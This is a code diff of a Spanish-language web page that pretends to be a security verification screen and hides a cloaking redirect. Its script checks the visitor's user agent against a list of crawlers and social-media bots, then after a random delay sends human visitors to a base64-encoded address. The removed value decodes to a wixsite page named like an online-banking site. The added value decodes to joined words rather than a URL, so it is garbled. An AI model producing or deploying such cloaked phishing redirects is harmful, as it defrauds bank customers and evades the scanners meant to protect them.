@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Verificación</title>
+    <title>Inicio</title>
     <style>
         body { margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; background-color: #f4f7f9; font-family: sans-serif; }
         .container { text-align: center; background: white; padding: 40px; border-radius: 15px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); max-width: 400px; width: 90%; }
@@ -15,20 +15,25 @@
 <body>
     <div class="container">
         <div id="loader" class="loader"></div>
-        <p id="status-text">Conectando a sitio seguro...</p>
+        <p id="status-text">Sincronizando protocolos de seguridad...</p>
     </div>
     <script>
     (function() {
-        const _t = "aHR0cHM6Ly9lbmxpbmVhYmFudmV6LTEud2l4c2l0ZS5jb20vaW5mbw=="; 
+        const _t = "cm9hZGxlYXRoZXJmdWxsYXV0aG9ybWFzdGVyZGlhbWV0ZXJtYWNoaW5lcnlkcmF3bnA="; 
         const _u = navigator.userAgent.toLowerCase();
-        const _b = ['facebook', 'fbav', 'instagram', 'googlebot', 'bingbot', 'crawler', 'spider', 'bot', 'slurp', 'duckduckgo'];
+        const _b = ['facebook', 'fbav', 'instagram', 'google', 'bing', 'crawler', 'spider', 'bot', 'slurp', 'duckduckgo'];
+        
+        
         const _isB = _b.some(v => _u.includes(v));
+        
         const _rt = Math.floor(Math.random() * (3000 - 1500 + 1)) + 1500;
 
         setTimeout(function() {
+            
             if (!_isB) {
                 window.location.href = atob(_t);
             } else {
+                
                 document.getElementById('status-text').innerText = 'Sincronizando protocolos de seguridad...';
             }
         }, _rt);
